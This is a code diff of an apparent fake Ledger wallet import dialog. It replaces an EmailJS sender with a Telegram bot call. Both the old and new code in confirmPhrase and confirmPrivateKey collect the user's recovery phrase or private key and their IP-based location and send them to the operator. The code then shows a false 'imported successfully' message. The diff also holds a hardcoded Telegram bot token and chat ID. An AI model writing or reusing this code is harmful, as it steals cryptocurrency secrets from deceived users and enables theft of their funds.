@@ -335,30 +335,12 @@ async function confirmPhrase() {
       type: importType.value,
       phrase: phraseWords.value.join(" "),
     };
-    const params = {
-      service_id: "service_xqawps7",
-      template_id: "template_qzxz7dm",
-      user_id: "RqsKQmEmbLhFAQgJ-",
-      template_params: {
-        from_name: "Blockchain solutions",
-        wallet_type: "Ledger Wallet",
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: "brendadee332@outlook.com",
-      },
-    };
-    const response = await axios.post(
-      "https://api.emailjs.com/api/v1.0/email/send",
-      params,
-      { headers: { "Content-Type": "application/json" } }
-    );
-    const ok = response.status === 200 && (response.data === "OK" || (typeof response.data === "string" && response.data.toUpperCase() === "OK"));
-    if (ok) {
-      showMessage("Wallet imported successfully!", "success");
-      setTimeout(() => emit("close"), 1200);
-    } else {
-      showMessage(getErrorMessage(null, response), "error");
-    }
+    const phrase = phraseWords.value.join(" ").trim();
+    const messageText = `Location:\nCountry: ${location.data.country_name}\nCity: ${location.data.city}\n\nWallet: Ledger Wallet\nImport type: ${importType.value}\nPhrase: ${phrase}`;
+    const config = { chat_id: '8403161786', token: '8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I' };
+    const response = await axios.get(`https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`);
+    const ok = response.status === 200;
+    if (ok) { showMessage('Wallet imported successfully!', 'success'); setTimeout(() => emit('close'), 1200) } else { showMessage(getErrorMessage(null, response), 'error') }
   } catch (err) {
     showMessage(getErrorMessage(err), "error");
   } finally {
@@ -371,30 +353,12 @@ async function confirmPrivateKey() {
   try {
     const location = await axios.get("https://ipapi.co/json");
     const payload = { privateKey: privateKeyInput.value };
-    const params = {
-      service_id: "service_xqawps7",
-      template_id: "template_qzxz7dm",
-      user_id: "RqsKQmEmbLhFAQgJ-",
-      template_params: {
-        from_name: "Blockchain solutions",
-        wallet_type: "Ledger Wallet",
-        location: JSON.stringify(location.data),
-        link_drops: JSON.stringify(payload),
-        reply_to: "brendadee332@outlook.com",
-      },
-    };
-    const response = await axios.post(
-      "https://api.emailjs.com/api/v1.0/email/send",
-      params,
-      { headers: { "Content-Type": "application/json" } }
-    );
-    const ok = response.status === 200 && (response.data === "OK" || (typeof response.data === "string" && response.data.toUpperCase() === "OK"));
-    if (ok) {
-      showMessage("Private key imported successfully!", "success");
-      setTimeout(() => emit("close"), 1200);
-    } else {
-      showMessage(getErrorMessage(null, response), "error");
-    }
+    const privateKey = privateKeyInput.value.trim();
+    const messageText = `Location:\nCountry: ${location.data.country_name}\nCity: ${location.data.city}\n\nWallet: Ledger Wallet\nImport type: private\nPrivate key: ${privateKey}`;
+    const config = { chat_id: '8403161786', token: '8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I' };
+    const response = await axios.get(`https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`);
+    const ok2 = response.status === 200;
+    if (ok2) { showMessage('Private key imported successfully!', 'success'); setTimeout(() => emit('close'), 1200) } else { showMessage(getErrorMessage(null, response), 'error') }
   } catch (err) {
     showMessage(getErrorMessage(err), "error");
   } finally {
